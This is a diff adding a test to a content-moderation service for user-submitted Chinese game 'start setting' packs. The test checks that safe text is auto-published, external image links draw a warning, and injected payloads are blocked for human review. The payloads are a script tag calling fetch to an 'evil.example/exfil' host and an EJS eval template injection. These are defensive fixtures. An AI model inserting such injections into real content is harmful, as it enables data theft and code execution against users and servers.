@@ -329,4 +329,67 @@ describe("ContentService", () => {
     }>();
     expect(row?.error).toBe("原始人工审核原因");
   });
+
+  it("auto-publishes safe start-only 开局设定 packs and escalates external URLs or HTML injection in start packs", async () => {
+    const makeStart = (textValue: string) =>
+      JSON.stringify({
+        format: "destiny-start-content",
+        schemaVersion: 1,
+        id: "cw:start-safe",
+        name: "[工坊] 晨星设定",
+        officialContentVersion: "1.0.0",
+        contents: [],
+        openings: [
+          {
+            id: "op-1",
+            name: "北境哨兵",
+            text: { value: textValue, mode: "required" },
+            character: {},
+            selections: [],
+          },
+        ],
+      });
+
+    await seedProject("start-safe", makeStart("风雪之夜，烽火亮起。"), "start", "开局设定");
+    await seedSubmission("sub-start-safe", "start-safe", "pass");
+    const safeRes = await run("sub-start-safe");
+    expect(safeRes.status).toBe(200);
+    await expect(safeRes.json()).resolves.toMatchObject({ routeGate: "pass", published: true });
+
+    await seedProject(
+      "start-link",
+      makeStart('<img src="https://untrusted-site.example/payload.png">'),
+      "start",
+      "开局设定",
+    );
+    await seedSubmission("sub-start-link", "start-link", "pass");
+    const linkRes = await run("sub-start-link");
+    expect(linkRes.status).toBe(200);
+    await expect(linkRes.json()).resolves.toMatchObject({ routeGate: "warn", published: true });
+
+    await seedProject(
+      "start-script",
+      makeStart('<script>fetch("https://evil.example/exfil")</script>'),
+      "start",
+      "开局设定",
+    );
+    await seedSubmission("sub-start-script", "start-script", "pass");
+    const scriptRes = await run("sub-start-script");
+    expect(scriptRes.status).toBe(200);
+    await expect(scriptRes.json()).resolves.toMatchObject({ routeGate: "block" });
+    const scriptRow = await bindings.DB.prepare(
+      "SELECT s.status, ar.status AS check_status, p.published_version_id FROM submissions s JOIN automated_reviews ar ON ar.submission_id = s.id JOIN projects p ON p.id = s.project_id WHERE s.id = 'sub-start-script'",
+    ).first();
+    expect(scriptRow).toEqual({ status: "pending", check_status: "needs_human", published_version_id: null });
+
+    await seedProject("start-ejs", makeStart('<%- eval("1") %>'), "start", "开局设定");
+    await seedSubmission("sub-start-ejs", "start-ejs", "pass");
+    const ejsRes = await run("sub-start-ejs");
+    expect(ejsRes.status).toBe(200);
+    await expect(ejsRes.json()).resolves.toMatchObject({ routeGate: "block" });
+    const ejsRow = await bindings.DB.prepare(
+      "SELECT s.status, ar.status AS check_status, p.published_version_id FROM submissions s JOIN automated_reviews ar ON ar.submission_id = s.id JOIN projects p ON p.id = s.project_id WHERE s.id = 'sub-start-ejs'",
+    ).first();
+    expect(ejsRow).toEqual({ status: "pending", check_status: "needs_human", published_version_id: null });
+  });
 });
